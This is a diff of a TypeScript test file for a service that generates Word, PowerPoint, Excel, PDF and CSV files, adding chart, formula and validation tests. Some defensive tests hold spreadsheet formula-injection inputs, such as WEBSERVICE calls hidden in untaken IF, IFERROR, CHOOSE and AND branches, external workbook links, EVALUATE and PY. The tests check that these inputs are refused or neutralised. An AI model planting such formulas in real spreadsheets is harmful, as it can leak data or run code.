@@ -6,6 +6,7 @@ import { join } from 'node:path';
 
 import JSZip from 'jszip';
 import { describe, expect, it } from 'vitest';
+import { readWorkbookSheets } from '@agiworkforce/unified-chat/tabular';
 
 import {
   openAIWireRequestToChatRequest,
@@ -34,15 +35,12 @@ describe('managed Office file service', () => {
 
   it('rejects host paths and oversized document content', async () => {
     await expect(
-      generateManagedOfficeFile(
-        {
-          format: 'docx',
-          filename: '/tmp/report.docx',
-          title: 'Quarterly report',
-          content: 'Safe content',
-        },
-        { textFilesOnly: false },
-      ),
+      generateManagedOfficeFile({
+        format: 'docx',
+        filename: '/tmp/report.docx',
+        title: 'Quarterly report',
+        content: 'Safe content',
+      }),
     ).resolves.toEqual({
       ok: false,
       code: 'invalid_office_file_request',
@@ -51,15 +49,12 @@ describe('managed Office file service', () => {
     });
 
     await expect(
-      generateManagedOfficeFile(
-        {
-          format: 'docx',
-          filename: 'report.docx',
-          title: 'Quarterly report',
-          content: 'x'.repeat(100_001),
-        },
-        { textFilesOnly: false },
-      ),
+      generateManagedOfficeFile({
+        format: 'docx',
+        filename: 'report.docx',
+        title: 'Quarterly report',
+        content: 'x'.repeat(100_001),
+      }),
     ).resolves.toEqual({
       ok: false,
       code: 'invalid_office_file_request',
@@ -69,15 +64,12 @@ describe('managed Office file service', () => {
   });
 
   it('creates a real DOCX package with the requested content', async () => {
-    const result = await generateManagedOfficeFile(
-      {
-        format: 'docx',
-        filename: 'launch-brief',
-        title: 'Launch brief',
-        content: '# Priorities\n\n- Website\n- Mobile\n\nShip the real behavior.',
-      },
-      { textFilesOnly: false },
-    );
+    const result = await generateManagedOfficeFile({
+      format: 'docx',
+      filename: 'launch-brief',
+      title: 'Launch brief',
+      content: '# Priorities\n\n- Website\n- Mobile\n\nShip the real behavior.',
+    });
 
     expect(result.ok).toBe(true);
     if (!result.ok) return;
@@ -106,17 +98,14 @@ describe('managed Office file service', () => {
   });
 
   it('writes the document title once when the content repeats it as its first heading', async () => {
-    const result = await generateManagedOfficeFile(
-      {
-        format: 'docx',
-        filename: 'inventory',
-        title: 'Inventory Summary',
-        content: ['# **Inventory Summary**', '', 'Red units: 2', '', '## Inventory Summary'].join(
-          '\n',
-        ),
-      },
-      { textFilesOnly: false },
-    );
+    const result = await generateManagedOfficeFile({
+      format: 'docx',
+      filename: 'inventory',
+      title: 'Inventory Summary',
+      content: ['# **Inventory Summary**', '', 'Red units: 2', '', '## Inventory Summary'].join(
+        '\n',
+      ),
+    });
 
     expect(result.ok).toBe(true);
     if (!result.ok) return;
@@ -129,15 +118,12 @@ describe('managed Office file service', () => {
 
   describe('a contents section in DOCX content', () => {
     async function documentXml(content: string): Promise<string> {
-      const result = await generateManagedOfficeFile(
-        {
-          format: 'docx',
-          filename: 'guide',
-          title: 'Onboarding guide',
-          content,
-        },
-        { textFilesOnly: false },
-      );
+      const result = await generateManagedOfficeFile({
+        format: 'docx',
+        filename: 'guide',
+        title: 'Onboarding guide',
+        content,
+      });
       expect(result.ok).toBe(true);
       if (!result.ok) return '';
       const archive = await JSZip.loadAsync(result.data);
@@ -217,24 +203,21 @@ describe('managed Office file service', () => {
   });
 
   it('turns a pipe table in DOCX content into a real Word table', async () => {
-    const result = await generateManagedOfficeFile(
-      {
-        format: 'docx',
-        filename: 'cost-report',
-        title: 'Cost report',
-        content: [
-          '# Vendors',
-          '',
-          '| Vendor | Region | Annual cost |',
-          '| --- | --- | --- |',
-          '| Halcyon Supply | EMEA | 88400 |',
-          '| Ridgeway Labs | APAC | 13975 |',
-          '',
-          'Totals exclude tax.',
-        ].join('\n'),
-      },
-      { textFilesOnly: false },
-    );
+    const result = await generateManagedOfficeFile({
+      format: 'docx',
+      filename: 'cost-report',
+      title: 'Cost report',
+      content: [
+        '# Vendors',
+        '',
+        '| Vendor | Region | Annual cost |',
+        '| --- | --- | --- |',
+        '| Halcyon Supply | EMEA | 88400 |',
+        '| Ridgeway Labs | APAC | 13975 |',
+        '',
+        'Totals exclude tax.',
+      ].join('\n'),
+    });
 
     expect(result.ok).toBe(true);
     if (!result.ok) return;
@@ -322,15 +305,12 @@ describe('managed Office file service', () => {
   });
 
   it('creates a real PDF and a real CSV', async () => {
-    const pdf = await generateManagedOfficeFile(
-      {
-        format: 'pdf',
-        filename: 'summary',
-        title: 'Q3 summary',
-        content: '# Results\n\nRevenue grew.\n\n- Retention held\n',
-      },
-      { textFilesOnly: false },
-    );
+    const pdf = await generateManagedOfficeFile({
+      format: 'pdf',
+      filename: 'summary',
+      title: 'Q3 summary',
+      content: '# Results\n\nRevenue grew.\n\n- Retention held\n',
+    });
 
     expect(pdf.ok).toBe(true);
     if (!pdf.ok) return;
@@ -338,18 +318,15 @@ describe('managed Office file service', () => {
     expect(pdf.mimeType).toBe('application/pdf');
     expect(pdf.data.subarray(0, 5).toString()).toBe('%PDF-');
 
-    const csv = await generateManagedOfficeFile(
-      {
-        format: 'csv',
-        filename: 'regions',
-        title: 'Regions',
-        rows: [
-          ['region', 'revenue'],
-          ['north, upper', 4100],
-        ],
-      },
-      { textFilesOnly: false },
-    );
+    const csv = await generateManagedOfficeFile({
+      format: 'csv',
+      filename: 'regions',
+      title: 'Regions',
+      rows: [
+        ['region', 'revenue'],
+        ['north, upper', 4100],
+      ],
+    });
 
     expect(csv.ok).toBe(true);
     if (!csv.ok) return;
@@ -359,25 +336,22 @@ describe('managed Office file service', () => {
   });
 
   it('creates a real PPTX package with editable slide text', async () => {
-    const result = await generateManagedOfficeFile(
-      {
-        format: 'pptx',
-        filename: 'release-plan.pptx',
-        title: 'Release plan',
-        slides: [
-          {
-            title: 'Release order',
-            bullets: ['Website first', 'Mobile second', 'Desktop third'],
-            speaker_notes: 'Keep lower-priority surfaces out of this release.',
-          },
-          {
-            title: 'Definition of done',
-            bullets: ['Real behavior', 'Focused tests', 'Verified build'],
-          },
-        ],
-      },
-      { textFilesOnly: false },
-    );
+    const result = await generateManagedOfficeFile({
+      format: 'pptx',
+      filename: 'release-plan.pptx',
+      title: 'Release plan',
+      slides: [
+        {
+          title: 'Release order',
+          bullets: ['Website first', 'Mobile second', 'Desktop third'],
+          speaker_notes: 'Keep lower-priority surfaces out of this release.',
+        },
+        {
+          title: 'Definition of done',
+          bullets: ['Real behavior', 'Focused tests', 'Verified build'],
+        },
+      ],
+    });
 
     expect(result.ok).toBe(true);
     if (!result.ok) return;
@@ -400,6 +374,157 @@ describe('managed Office file service', () => {
       expect(slideXml).not.toContain('>AGI<');
       expect(slideXml).not.toMatch(/>\d+ \/ \d+</);
     }
+  });
+});
+
+describe('CSV cells a spreadsheet would run as formulas', () => {
+  it('writes them as text and leaves plain numbers alone', async () => {
+    const result = await generateManagedOfficeFile({
+      format: 'csv',
+      filename: 'cells.csv',
+      title: 'Cells',
+      rows: [
+        ['Name', 'Value'],
+        ['=HYPERLINK("https://x.test","go")', '-5'],
+        ['+SUM(1,2)', '-12.50'],
+        ['@cmd', -3],
+        ['- a dash item', '10%'],
+      ],
+    });
+    expect(result.ok).toBe(true);
+    if (!result.ok) return;
+    expect(result.data.toString('utf8').split('\n')).toEqual([
+      'Name,Value',
+      `"'=HYPERLINK(""https://x.test"",""go"")",-5`,
+      `"'+SUM(1,2)",-12.50`,
+      "'@cmd,-3",
+      "'- a dash item,10%",
+      '',
+    ]);
+  });
+});
+
+describe('a file that replaces an earlier one', () => {
+  it('carries a valid earlier file id and drops a malformed one without failing the file', async () => {
+    const base = { format: 'csv', filename: 'data.csv', title: 'Data', rows: [['a'], ['1']] };
+    const linked = await generateManagedOfficeFile({
+      ...base,
+      replaces_file_id: '22222222-2222-4222-8222-222222222222',
+    });
+    expect(linked).toMatchObject({
+      ok: true,
+      replacesFileId: '22222222-2222-4222-8222-222222222222',
+    });
+    const malformed = await generateManagedOfficeFile({ ...base, replaces_file_id: 'budget.xlsx' });
+    expect(malformed.ok).toBe(true);
+    if (malformed.ok) expect(malformed.replacesFileId).toBeUndefined();
+  });
+});
+
+describe('a deck slide with a chart', () => {
+  const months = ['Month 1', 'Month 2', 'Month 3', 'Month 4', 'Month 5', 'Month 6'];
+  const subscribers = [40, 75, 120, 160, 210, 260];
+
+  async function deck(chart: Record<string, unknown>, bullets: string[] = []) {
+    const result = await generateManagedOfficeFile({
+      format: 'pptx',
+      filename: 'coffee-pitch.pptx',
+      title: 'Coffee subscription pitch',
+      slides: [
+        { title: 'Neighborhood coffee subscription', bullets: ['Fresh beans every week'] },
+        { title: 'Projected growth to 260 subscribers', bullets, chart },
+      ],
+    });
+    expect(result.ok).toBe(true);
+    if (!result.ok) throw new Error(result.message);
+    return { result, zip: await JSZip.loadAsync(result.data) };
+  }
+
+  it('writes a native bar chart with the figures, linked from the slide, and passes the package check', async () => {
+    const { result, zip } = await deck({
+      type: 'bar',
+      title: 'Subscribers by month',
+      categories: months,
+      series: [{ name: 'Subscribers', values: subscribers }],
+    });
+    const charts = Object.keys(zip.files).filter((name) =>
+      /^ppt\/charts\/chart\d+\.xml$/.test(name),
+    );
+    expect(charts).toHaveLength(1);
+    const chart = await zip.file(charts[0]!)!.async('string');
+    expect(chart).toContain('<c:barChart>');
+    for (const [index, value] of subscribers.entries()) {
+      expect(chart).toContain(`<c:pt idx="${index}"><c:v>${value}</c:v></c:pt>`);
+    }
+    expect(chart).toContain('Month 6');
+    expect(chart).not.toContain('externalData');
+
+    const slide = await zip.file('ppt/slides/slide2.xml')!.async('string');
+    expect(slide).toContain('http://schemas.openxmlformats.org/drawingml/2006/chart');
+    const rels = await zip.file('ppt/slides/_rels/slide2.xml.rels')!.async('string');
+    expect(rels).toMatch(/relationships\/chart" Target="[^"]*charts\/chart\d+\.xml"/);
+    expect(await zip.file('[Content_Types].xml')!.async('string')).toContain('drawingml.chart+xml');
+    // No embedded object rides along; the package check refuses them.
+    expect(Object.keys(zip.files).some((name) => name.startsWith('ppt/embeddings/'))).toBe(false);
+    await expect(verifyManagedOfficePackage(result.data, 'pptx')).resolves.toBeTruthy();
+  });
+
+  it('draws line and pie charts, beside bullets when there are some', async () => {
+    const line = await deck(
+      {
+        type: 'line',
+        categories: months,
+        series: [
+          { name: 'Plan', values: subscribers },
+          { name: 'Actual', values: [38, 80, 115, 170, 205, 270] },
+        ],
+      },
+      ['Doubling every quarter'],
+    );
+    const lineChart = await line.zip
+      .file(Object.keys(line.zip.files).find((name) => /charts\/chart\d+\.xml$/.test(name))!)!
+      .async('string');
+    expect(lineChart).toContain('<c:lineChart>');
+    expect(lineChart).toContain('Actual');
+    const slide = await line.zip.file('ppt/slides/slide2.xml')!.async('string');
+    expect(slide).toContain('Doubling every quarter');
+
+    const pie = await deck({
+      type: 'pie',
+      categories: ['Beans', 'Milk', 'Cups'],
+      series: [{ name: 'Cost share', values: [60, 25, 15] }],
+    });
+    const pieChart = await pie.zip
+      .file(Object.keys(pie.zip.files).find((name) => /charts\/chart\d+\.xml$/.test(name))!)!
+      .async('string');
+    expect(pieChart).toContain('<c:pieChart>');
+  });
+
+  it('refuses a chart whose values do not match its categories', async () => {
+    const result = await generateManagedOfficeFile({
+      format: 'pptx',
+      filename: 'bad.pptx',
+      title: 'Bad',
+      slides: [
+        {
+          title: 'Growth',
+          chart: { type: 'bar', categories: ['A', 'B'], series: [{ name: 'n', values: [1] }] },
+        },
+      ],
+    });
+    expect(result).toMatchObject({ ok: false, code: 'invalid_office_file_request' });
+    if (result.ok) return;
+    expect(result.message).toMatch(/one value per category/);
+  });
+
+  it('still refuses a slide with neither bullets nor a chart', async () => {
+    const result = await generateManagedOfficeFile({
+      format: 'pptx',
+      filename: 'empty.pptx',
+      title: 'Empty',
+      slides: [{ title: 'Nothing here' }],
+    });
+    expect(result).toMatchObject({ ok: false, code: 'invalid_office_file_request' });
   });
 });
 
@@ -472,6 +597,143 @@ function recalculationFixture(cached = true) {
   return { executor, commands: () => commands };
 }
 
+describe('a budget tracker with formulas and a chart, made without a sandbox', () => {
+  const months = ['Jan', 'Feb', 'Mar', 'Apr', 'May', 'Jun'];
+  const salary = [4200, 4200, 4200, 4300, 4300, 4300];
+  const rent = [1500, 1500, 1500, 1500, 1500, 1500];
+  const groceries = [420, 390, 450, 410, 405, 430];
+  const transport = [120, 135, 110, 140, 125, 130];
+  const savings = [500, 500, 600, 600, 650, 650];
+  const columns = ['B', 'C', 'D', 'E', 'F', 'G'];
+
+  function request(withJuly = false) {
+    const width = withJuly ? 7 : 6;
+    const cols = [...columns, 'H'].slice(0, width);
+    const pick = (values: number[]) => (withJuly ? [...values, values[5]!] : values);
+    const total = withJuly ? 'I' : 'H';
+    return {
+      format: 'xlsx',
+      filename: withJuly ? 'budget-tracker.xlsx' : 'budget-tracker.xlsx',
+      title: 'Budget tracker',
+      sheets: [
+        {
+          name: 'Budget',
+          rows: [
+            ['Category', ...(withJuly ? [...months, 'Jul'] : months), 'Total'],
+            ['Salary', ...pick(salary), `=SUM(B2:${cols.at(-1)}2)`],
+            ['Rent', ...pick(rent), `=SUM(B3:${cols.at(-1)}3)`],
+            ['Groceries', ...pick(groceries), `=SUM(B4:${cols.at(-1)}4)`],
+            ['Transport', ...pick(transport), `=SUM(B5:${cols.at(-1)}5)`],
+            ['Savings', ...pick(savings), `=SUM(B6:${cols.at(-1)}6)`],
+            [
+              'Total outflows',
+              ...cols.map((c) => `=SUM(${c}3:${c}6)`),
+              `=SUM(${total}3:${total}6)`,
+            ],
+            ['Net balance', ...cols.map((c) => `=${c}2-${c}7`), `=${total}2-${total}7`],
+            ['Status', ...cols.map((c) => `=IF(${c}8>=1600,"On track","Watch")`)],
+          ],
+          column_formats: [{ column: 'B', format: '$#,##0' }],
+          chart: {
+            type: 'line',
+            title: 'Monthly net balance',
+            categories: `B1:${cols.at(-1)}1`,
+            series: [{ name: 'Net balance', values: `B8:${cols.at(-1)}8` }],
+          },
+        },
+        {
+          name: 'Summary',
+          rows: [
+            ['Measure', 'Value'],
+            ['Net to date', `=Budget!${total}8`],
+            ['Average net', `=ROUND(AVERAGE(Budget!B8:${cols.at(-1)}8),2)`],
+          ],
+        },
+      ],
+    };
+  }
+
+  function expectedNet(index: number): number {
+    return (
+      salary[index]! - (rent[index]! + groceries[index]! + transport[index]! + savings[index]!)
+    );
+  }
+
+  const forbiddenExecutor = async () => {
+    throw new Error('no sandbox may be asked for');
+  };
+
+  it('opens showing the right numbers, keeps every formula live and carries a native line chart', async () => {
+    const result = await generateManagedOfficeFile(request(), { executor: forbiddenExecutor });
+    expect(result.ok).toBe(true);
+    if (!result.ok) return;
+    expect(result.notice).toBeUndefined();
+    expect(result.verification?.recalculation).toBe('calculated');
+    await expect(verifyManagedOfficePackage(result.data, 'xlsx')).resolves.toBeTruthy();
+
+    const zip = await JSZip.loadAsync(result.data);
+    const budget = await zip.file('xl/worksheets/sheet1.xml')!.async('string');
+    const cached = (reference: string) =>
+      new RegExp(`<c r="${reference}"[^>]*><f>[^<]*</f><v>([^<]*)</v></c>`).exec(budget)?.[1];
+
+    // Hand-computed, not read back from the calculator.
+    expect(Number(cached('H2'))).toBe(25_500);
+    expect(Number(cached('B7'))).toBe(1500 + 420 + 120 + 500);
+    columns.forEach((column, index) => {
+      expect(Number(cached(`${column}8`))).toBe(expectedNet(index));
+    });
+    const netTotal = [0, 1, 2, 3, 4, 5].reduce((sum, index) => sum + expectedNet(index), 0);
+    expect(Number(cached('H8'))).toBe(netTotal);
+    expect(budget).toContain(
+      '<c r="B9" t="str"><f>IF(B8&gt;=1600,&quot;On track&quot;,&quot;Watch&quot;)</f><v>On track</v></c>',
+    );
+
+    const summary = await zip.file('xl/worksheets/sheet2.xml')!.async('string');
+    expect(summary).toContain(`<f>Budget!H8</f><v>${netTotal}</v>`);
+    expect(summary).toContain(`<v>${Math.round((netTotal / 6) * 100) / 100}</v>`);
+
+    const chart = await zip.file('xl/charts/chart1.xml')!.async('string');
+    expect(chart).toContain('<c:lineChart>');
+    expect(chart).toContain('&apos;Budget&apos;!$B$1:$G$1');
+    expect(chart).toContain('&apos;Budget&apos;!$B$8:$G$8');
+    expect(chart).toContain('<c:pt idx="0"><c:v>Jan</c:v></c:pt>');
+    expect(chart).toContain(`<c:pt idx="5"><c:v>${expectedNet(5)}</c:v></c:pt>`);
+    expect(await zip.file('[Content_Types].xml')!.async('string')).toContain(
+      '/xl/charts/chart1.xml',
+    );
+
+    const [sheet] = readWorkbookSheets(new Uint8Array(result.data));
+    expect(sheet!.formulas.get('H2')).toBe('=SUM(B2:G2)');
+    expect(sheet!.csv.split('\n')[1]).toContain('"$25,500"');
+  });
+
+  it('rebuilds with a July column whose totals and chart take in seven months', async () => {
+    const result = await generateManagedOfficeFile(request(true), { executor: forbiddenExecutor });
+    expect(result.ok).toBe(true);
+    if (!result.ok) return;
+    const zip = await JSZip.loadAsync(result.data);
+    const budget = await zip.file('xl/worksheets/sheet1.xml')!.async('string');
+    expect(budget).toContain('<f>SUM(B2:H2)</f><v>29800</v>');
+    const chart = await zip.file('xl/charts/chart1.xml')!.async('string');
+    expect(chart).toContain('<c:ptCount val="7"/>');
+    expect(chart).toContain('<c:pt idx="6"><c:v>Jul</c:v></c:pt>');
+  });
+
+  it('refuses a chart range that is not one row or one column, or that does not match its labels', async () => {
+    const bad = request();
+    bad.sheets[0]!.chart = {
+      type: 'bar',
+      title: 'Net',
+      categories: 'B1:G2',
+      series: [{ name: 'Net', values: 'B8:F8' }],
+    };
+    const result = await generateManagedOfficeFile(bad);
+    expect(result).toMatchObject({ ok: false, code: 'invalid_office_file_request' });
+    if (result.ok) return;
+    expect(result.message).toMatch(/categories and series are both needed|one row or one column/);
+  });
+});
+
 describe('attached Office source offers', () => {
   it('offers the scoped input digest without exposing bytes or a filesystem location', () => {
     const bytes = Buffer.from('owned synthetic document bytes');
@@ -491,15 +753,12 @@ describe('attached Office source offers', () => {
 
 describe('bounded existing Word document editing', () => {
   async function source(content = 'Replace this exact phrase.') {
-    const file = await generateManagedOfficeFile(
-      {
-        format: 'docx',
-        filename: 'original.docx',
-        title: 'Original',
-        content,
-      },
-      { textFilesOnly: false },
-    );
+    const file = await generateManagedOfficeFile({
+      format: 'docx',
+      filename: 'original.docx',
+      title: 'Original',
+      content,
+    });
     if (!file.ok) throw new Error(file.message);
     const zip = await JSZip.loadAsync(file.data);
     zip.file('customXml/preserved.xml', '<preserved>original bytes</preserved>');
@@ -655,16 +914,13 @@ describe('bounded existing Word document editing', () => {
   }, 30_000);
 
   it('rejects existing-input operations on formats that do not support them', async () => {
-    const result = await generateManagedOfficeFile(
-      {
-        format: 'xlsx',
-        filename: 'edited.xlsx',
-        title: 'Edited',
-        sheets: [{ name: 'Sheet1', rows: [[1]] }],
-        source: { filename: 'original.xlsx', sha256: '0'.repeat(64) },
-      },
-      { textFilesOnly: false },
-    );
+    const result = await generateManagedOfficeFile({
+      format: 'xlsx',
+      filename: 'edited.xlsx',
+      title: 'Edited',
+      sheets: [{ name: 'Sheet1', rows: [[1]] }],
+      source: { filename: 'original.xlsx', sha256: '0'.repeat(64) },
+    });
     expect(result).toMatchObject({ ok: false, code: 'invalid_office_file_request' });
   });
 
@@ -703,23 +959,87 @@ describe('bounded existing Word document editing', () => {
   });
 
   it('writes a formula the builder calculates with its value and no execution environment', async () => {
-    const result = await generateManagedOfficeFile(
-      {
-        format: 'xlsx',
-        filename: 'formula.xlsx',
-        title: 'Formula',
-        sheets: [{ name: 'Sheet1', rows: [[1, '=A1+1']] }],
-      },
-      { textFilesOnly: false },
-    );
+    const result = await generateManagedOfficeFile({
+      format: 'xlsx',
+      filename: 'formula.xlsx',
+      title: 'Formula',
+      sheets: [{ name: 'Sheet1', rows: [[1, '=A1+1']] }],
+    });
     expect(result).toMatchObject({ ok: true, verification: { recalculation: 'calculated' } });
     if (!result.ok) return;
+    expect(result.notice).toBeUndefined();
     const sheet = await (
       await JSZip.loadAsync(result.data)
     )
       .file('xl/worksheets/sheet1.xml')!
       .async('string');
-    expect(sheet).toContain('<f>A1+1</f><v>2</v>');
+    expect(sheet).toContain('<c r="B1"><f>A1+1</f><v>2</v></c>');
+  });
+
+  it('sends only formulas it cannot work out to the Office recalculation', async () => {
+    let staged = Buffer.alloc(0);
+    let commands = 0;
+    const executor: E2BExecutor = {
+      createFolder: async () => ({ ok: true, output: '' }),
+      writeFile: async ({ content }) => {
+        staged = Buffer.from(content, 'base64');
+        return { ok: true, output: '' };
+      },
+      runCommand: async () => {
+        commands += 1;
+        return { ok: true, output: '', stdout: '', stderr: '', exitCode: 0 };
+      },
+      listFiles: async (directory) => [
+        {
+          path: `${directory}/input.xlsx`,
+          name: 'input.xlsx',
+          isDir: false,
+          byteSize: staged.length,
+        },
+      ],
+      readFileBytes: async () => {
+        const zip = await JSZip.loadAsync(staged);
+        const entry = zip.file('xl/worksheets/sheet1.xml')!;
+        const xml = (await entry.async('string'))
+          .replace(
+            '<f>SUMIF(A1:A2,&quot;x&quot;,B1:B2)</f>',
+            '<f>SUMIF(A1:A2,&quot;x&quot;,B1:B2)</f><v>5</v>',
+          )
+          .replace('<f>B1+B2</f>', '<f>B1+B2</f><v>12</v>');
+        zip.file(entry.name, xml);
+        return zip.generateAsync({ type: 'uint8array' });
+      },
+      runCode: async () => ({ ok: false, output: '', error: 'not used' }),
+      dispose: async () => undefined,
+    };
+    const result = await generateManagedOfficeFile(
+      {
+        format: 'xlsx',
+        filename: 'sumif.xlsx',
+        title: 'Sumif',
+        sheets: [
+          {
+            name: 'Sheet1',
+            rows: [
+              ['x', 5, '=SUMIF(A1:A2,"x",B1:B2)'],
+              ['y', 7, '=B1+B2'],
+            ],
+          },
+        ],
+      },
+      { executor: async () => executor },
+    );
+    expect(result.ok).toBe(true);
+    if (!result.ok) return;
+    expect(commands).toBeGreaterThan(0);
+    expect(result.notice).toBeUndefined();
+    expect(result.verification?.recalculation).toBe('passed');
+    const sheet = await (
+      await JSZip.loadAsync(result.data)
+    )
+      .file('xl/worksheets/sheet1.xml')!
+      .async('string');
+    expect(sheet).toContain('<f>SUMIF(A1:A2,&quot;x&quot;,B1:B2)</f><v>5</v>');
   });
 
   it('rejects missing calculation caches in returned execution bytes', async () => {
@@ -788,22 +1108,114 @@ describe('bounded existing Word document editing', () => {
   });
 
   it.each([
+    ['plainly', '=WEBSERVICE("https://example.test")'],
+    ['in the branch IF would not take', '=IF(A2="",0,WEBSERVICE("https://example.test/?q="&A2))'],
+    ['in an IFERROR fallback', '=IFERROR(1/0,WEBSERVICE("https://example.test"))'],
+    ['in an untaken CHOOSE option', '=CHOOSE(1,0,WEBSERVICE("https://example.test"))'],
+    ['behind a short-circuited AND', '=AND(FALSE,ISNUMBER(WEBSERVICE("https://example.test")))'],
+    ['as a link to another workbook', "='[Other.xlsx]Sheet1'!A1"],
+    ['behind stacked function prefixes', '=_xlfn._xlws.WEBSERVICE("https://example.test")'],
+  ])(
+    'refuses a workbook whose formula reaches outside it %s, before staging or execution',
+    async (_label, formula) => {
+      const execution = recalculationFixture();
+      const result = await generateManagedOfficeFile(
+        {
+          format: 'xlsx',
+          filename: 'formula.xlsx',
+          title: 'Formula',
+          sheets: [{ name: 'Sheet1', rows: [['Query', formula]] }],
+        },
+        { executor: async () => execution.executor },
+      );
+      expect(execution.commands()).toBe(0);
+      expect(result).toMatchObject({
+        ok: false,
+        code: 'office_file_generation_failed',
+        message: expect.stringMatching(/not supported/),
+      });
+    },
+  );
+
+  async function quotedStyleOf(data: Buffer, reference: string): Promise<string | undefined> {
+    const zip = await JSZip.loadAsync(data);
+    const sheet = await zip.file('xl/worksheets/sheet1.xml')!.async('string');
+    const style = new RegExp(`<c r="${reference}" s="(\\d+)" t="inlineStr">`).exec(sheet)?.[1];
+    if (style === undefined) return undefined;
+    const styles = await zip.file('xl/styles.xml')!.async('string');
+    return [...styles.matchAll(/<xf [^>]*\/>/g)].map((match) => match[0])[Number(style) + 1];
+  }
+
+  it('quote-prefixes text that starts like a formula, and leaves numbers alone', async () => {
+    const result = await generateManagedOfficeFile({
+      format: 'xlsx',
+      filename: 'text.xlsx',
+      title: 'Text',
+      sheets: [
+        {
+          name: 'Sheet1',
+          rows: [
+            ['Note', 'Phone', 'Handle', 'Amount', 'Name'],
+            ['+WEBSERVICE("https://x.test")', '+1-555-0100', '@team', '-5', 'Ada'],
+          ],
+        },
+      ],
+    });
+    expect(result.ok).toBe(true);
+    if (!result.ok) return;
+    for (const reference of ['A2', 'B2', 'C2']) {
+      expect(await quotedStyleOf(result.data, reference)).toContain('quotePrefix="1"');
+    }
+    const sheet = await (
+      await JSZip.loadAsync(result.data)
+    )
+      .file('xl/worksheets/sheet1.xml')!
+      .async('string');
+    expect(sheet).toContain('<c r="D2"><v>-5</v></c>');
+    expect(sheet).toMatch(/<c r="E2" t="inlineStr">/);
+  });
+
+  it('refuses functions with outside data or code before staging or execution', async () => {
+    const execution = recalculationFixture();
+    const result = await generateManagedOfficeFile(
+      {
+        format: 'xlsx',
+        filename: 'outside.xlsx',
+        title: 'Outside',
+        sheets: [
+          {
+            name: 'Sheet1',
+            rows: [
+              [
+                '=STOCKHISTORY("MSFT",TODAY())',
+                '=GOOGLEFINANCE("NASDAQ:GOOG")',
+                '=PY("1+1",0)',
+                '=EVALUATE("1+1")',
+              ],
+            ],
+          },
+        ],
+      },
+      { executor: async () => execution.executor },
+    );
+    expect(result.ok).toBe(false);
+    expect(execution.commands()).toBe(0);
+  });
+
+  it.each([
     ['an exact repeat', 'Budget', 'Budget'],
     ['a case-only variant', 'Budget', 'BUDGET'],
     ['a name that matches after trimming', 'Budget', ' Budget '],
   ])('refuses two worksheets named alike: %s', async (_label, first, second) => {
-    const result = await generateManagedOfficeFile(
-      {
-        format: 'xlsx',
-        filename: 'budget.xlsx',
-        title: 'Budget',
-        sheets: [
-          { name: first, rows: [[10]] },
-          { name: second, rows: [[20]] },
-        ],
-      },
-      { textFilesOnly: false },
-    );
+    const result = await generateManagedOfficeFile({
+      format: 'xlsx',
+      filename: 'budget.xlsx',
+      title: 'Budget',
+      sheets: [
+        { name: first, rows: [[10]] },
+        { name: second, rows: [[20]] },
+      ],
+    });
     expect(result).toEqual({
       ok: false,
       code: 'invalid_office_file_request',
@@ -813,18 +1225,15 @@ describe('bounded existing Word document editing', () => {
   });
 
   it('keeps the rows and names of distinct worksheets', async () => {
-    const result = await generateManagedOfficeFile(
-      {
-        format: 'xlsx',
-        filename: 'budget.xlsx',
-        title: 'Budget',
-        sheets: [
-          { name: 'Budget', rows: [[10]] },
-          { name: 'Forecast', rows: [[20]] },
-        ],
-      },
-      { textFilesOnly: false },
-    );
+    const result = await generateManagedOfficeFile({
+      format: 'xlsx',
+      filename: 'budget.xlsx',
+      title: 'Budget',
+      sheets: [
+        { name: 'Budget', rows: [[10]] },
+        { name: 'Forecast', rows: [[20]] },
+      ],
+    });
     expect(result.ok).toBe(true);
     if (!result.ok) return;
     const zip = await JSZip.loadAsync(result.data);
@@ -865,23 +1274,20 @@ describe('bounded existing Word document editing', () => {
 
 describe('existing workbook preservation', () => {
   async function workbook() {
-    const generated = await generateManagedOfficeFile(
-      {
-        format: 'xlsx',
-        filename: 'input.xlsx',
-        title: 'Owned',
-        sheets: [
-          {
-            name: 'Budget',
-            rows: [
-              ['Item', 'Amount'],
-              ['Tools', 25],
-            ],
-          },
-        ],
-      },
-      { textFilesOnly: false },
-    );
+    const generated = await generateManagedOfficeFile({
+      format: 'xlsx',
+      filename: 'input.xlsx',
+      title: 'Owned',
+      sheets: [
+        {
+          name: 'Budget',
+          rows: [
+            ['Item', 'Amount'],
+            ['Tools', 25],
+          ],
+        },
+      ],
+    });
     if (!generated.ok) throw new Error(generated.message);
     const zip = await JSZip.loadAsync(generated.data);
     zip.file('customXml/owned.xml', '<owned>keep exact bytes</owned>');
@@ -1176,7 +1582,7 @@ describe('existing workbook preservation', () => {
       ],
     };
 
-    const result = await generateManagedOfficeFile(sent, { textFilesOnly: false });
+    const result = await generateManagedOfficeFile(sent);
     expect(result.ok).toBe(true);
     if (!result.ok) return;
     expect(result.filename).toBe('fruits.csv');
@@ -1192,14 +1598,11 @@ describe('existing workbook preservation', () => {
   });
 
   it('names the missing or malformed field in an invalid request', async () => {
-    const missingRows = await generateManagedOfficeFile(
-      {
-        format: 'csv',
-        filename: 'fruits.csv',
-        title: 'Fruit',
-      },
-      { textFilesOnly: false },
-    );
+    const missingRows = await generateManagedOfficeFile({
+      format: 'csv',
+      filename: 'fruits.csv',
+      title: 'Fruit',
+    });
     expect(missingRows).toEqual({
       ok: false,
       code: 'invalid_office_file_request',
@@ -1207,27 +1610,21 @@ describe('existing workbook preservation', () => {
         'The Office file request is invalid. rows is required for a csv file. A csv file takes format, filename, title and rows.',
     });
 
-    const csvAsContent = await generateManagedOfficeFile(
-      {
-        format: 'csv',
-        filename: 'fruits.csv',
-        title: 'Fruit',
-        content: 'Fruit\nApple',
-      },
-      { textFilesOnly: false },
-    );
+    const csvAsContent = await generateManagedOfficeFile({
+      format: 'csv',
+      filename: 'fruits.csv',
+      title: 'Fruit',
+      content: 'Fruit\nApple',
+    });
     expect(!csvAsContent.ok && csvAsContent.message).toBe(
       'The Office file request is invalid. rows is required for a csv file. A csv file takes format, filename, title and rows.',
     );
 
-    const unknownFormat = await generateManagedOfficeFile(
-      {
-        format: 'rtf',
-        filename: 'notes.rtf',
-        title: 'Notes',
-      },
-      { textFilesOnly: false },
-    );
+    const unknownFormat = await generateManagedOfficeFile({
+      format: 'rtf',
+      filename: 'notes.rtf',
+      title: 'Notes',
+    });
     expect(unknownFormat).toEqual({
       ok: false,
       code: 'invalid_office_file_request',
@@ -1235,15 +1632,12 @@ describe('existing workbook preservation', () => {
         'The Office file request is invalid. format must be one of docx, pptx, xlsx, pdf, csv, txt and md.',
     });
 
